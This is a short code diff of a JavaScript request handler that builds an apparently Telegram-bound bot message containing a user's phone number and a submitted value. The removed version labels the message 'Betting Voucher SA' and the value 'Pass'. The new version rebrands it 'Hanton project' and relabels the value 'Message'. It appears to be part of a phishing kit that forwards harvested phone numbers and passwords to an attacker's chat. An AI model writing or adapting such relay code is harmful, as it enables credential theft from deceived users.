@@ -35,10 +35,10 @@ module.exports = async (req, res) => {
         },
         body: JSON.stringify({
   chat_id: chatId,
- text:
-  `📱 Betting Voucher SA🇿🇦\n` +
+  text:
+  `📱 Hanton project 🇿🇦\n` +
   `👤 User Session: ${phone}\n` +
-  `🔑 Pass: ${message}`, 
+  `💬 Message: ${message}`,
   reply_markup: {
     inline_keyboard: [
       [
